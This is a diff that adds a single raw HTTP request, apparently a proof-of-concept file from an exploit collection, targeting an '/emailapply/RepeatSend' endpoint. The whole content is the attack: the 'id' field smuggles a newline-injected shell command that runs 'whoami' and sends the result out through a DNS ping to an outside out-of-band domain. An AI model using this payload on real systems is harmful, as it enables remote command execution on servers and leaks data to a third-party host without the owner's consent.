@@ -1,0 +1,6 @@
+POST /emailapply/RepeatSend HTTP/1.1
+Host: your-ip
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Firefox/128.0
+Content-Type: application/x-www-form-urlencoded
+ 
+id='%0aping `whoami`.rksghqxnbe.dgrh3.cn%0a'
